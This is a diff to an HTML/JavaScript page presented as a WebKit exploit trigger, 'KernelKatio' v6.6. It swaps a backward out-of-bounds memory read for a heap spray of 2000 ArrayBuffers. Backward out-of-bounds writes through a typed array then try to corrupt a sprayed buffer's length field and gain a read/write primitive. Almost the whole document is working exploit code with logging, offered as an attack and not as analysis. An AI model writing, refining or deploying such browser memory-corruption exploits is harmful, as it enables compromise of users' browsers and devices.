@@ -3,25 +3,22 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v6.5 (Hex Leak)</title>
+    <title>KernelKatio WebKit Exploit v6.6 (Sweeper)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
         #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; }
-        #hexdump { color: #0ff; font-size: 14px; margin-top: 10px; border: 1px dashed #0ff; padding: 5px; word-break: break-all; user-select: all; }
         .highlight { color: #f00; font-weight: bold; }
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.5</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.6</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
-    <div id="hexdump"></div>
 
     <script>
         const logBox = document.getElementById("log");
         const statusEl = document.getElementById("status");
-        const hexdumpBox = document.getElementById("hexdump");
 
         function uiLog(text, highlight = false) {
             const time = new Date().toLocaleTimeString("en-US");
@@ -40,47 +37,60 @@
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- BACKWARD HEX LEAK v6.5 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- BACKWARD SWEEPER v6.6 (Size: ${TARGET_SIZE}) ---`);
 
             try {
+                // 1. Heap Spray: Wir füllen den Speicher mit 2000 ArrayBuffers
+                let spray = [];
+                for (let i = 0; i < 2000; i++) {
+                    spray.push(new ArrayBuffer(TARGET_SIZE));
+                }
+                uiLog(`Phase 1: Sprayed 2000 ArrayBuffers of size ${TARGET_SIZE}.`);
+
+                // 2. Der verwundbare Buffer
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Buffer allocated. Reading 64 bytes backwards...");
+                uiLog("Phase 2: Sweeping backwards (-4 to -2048 bytes)...");
 
-                let leakHex = "";
-                let nonZeroFound = false;
-                
-                // Lese 16 x 32-Bit Wörter (64 Bytes) rückwärts
-                for (let i = 1; i <= 16; i++) {
-                    let index = 0xFFFFFFFF - (i - 1); 
+                let corrupted = false;
+
+                // 3. Die Schleife: Wir schreiben 0xFFFFFFFF rückwärts
+                for (let offset = 1; offset <= 512; offset++) {
+                    // Index berechnen: 0xFFFFFFFF ist -1 (also -4 Bytes)
+                    let hugeIndex = 0xFFFFFFFF - (offset - 1);
+                    
                     try {
-                        let val = vulnView32[index];
-                        if (val !== 0) nonZeroFound = true;
-                        
-                        let hexStr = (val >>> 0).toString(16).padStart(8, '0');
-                        // Formatierung: Alle 4 Wörter ein Zeilenumbruch für bessere Lesbarkeit
-                        leakHex += "0x" + hexStr + " ";
-                        if (i % 4 === 0) leakHex += "\n";
+                        vulnView32[hugeIndex] = 0xFFFFFFFF; 
                     } catch (e) {
-                        leakHex += "[ERR] ";
+                        uiLog(`Write blocked/failed at offset -${offset * 4} bytes.`, true);
+                        break;
+                    }
+
+                    // 4. Check: Wurde ein ArrayBuffer getroffen?
+                    for (let i = 0; i < spray.length; i++) {
+                        let len = spray[i].byteLength;
+                        
+                        // Wenn die Länge nicht mehr TARGET_SIZE ist, haben wir den Header getroffen!
+                        if (len !== TARGET_SIZE) {
+                            uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
+                            uiLog(`Hit at backward offset: -${offset * 4} bytes!`, true);
+                            uiLog(`Corrupted ArrayBuffer index: ${i} | New Length: ${len}`, true);
+                            statusEl.textContent = `Status: EXPLOIT SUCCESS! R/W Primitive acquired.`;
+                            corrupted = true;
+                            return; // Stop!
+                        }
                     }
                 }
 
-                uiLog(`Data BEFORE buffer:`, true);
-                hexdumpBox.textContent = leakHex;
-
-                if (nonZeroFound) {
-                    uiLog(`!!! [NON-ZERO DATA FOUND] !!!`, true);
-                    statusEl.textContent = `Status: Success! Found non-zero data.`;
-                } else {
-                    uiLog("All zeros. Memory before buffer is empty on this device.", false);
-                    statusEl.textContent = `Status: Empty memory.`;
+                if (!corrupted) {
+                    uiLog(`Sweep complete. No corruption detected at size ${TARGET_SIZE}.`, false);
+                    statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No corruption).`;
                 }
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
-                uiLog(`CRITICAL ERROR: ${errMsg}`, true);
+                uiLog(`CRITICAL ERROR (Possible Crash/Hit): ${errMsg}`, true);
                 statusEl.textContent = `Status: EXPLOIT FAILED (${errMsg})`;
             }
         }
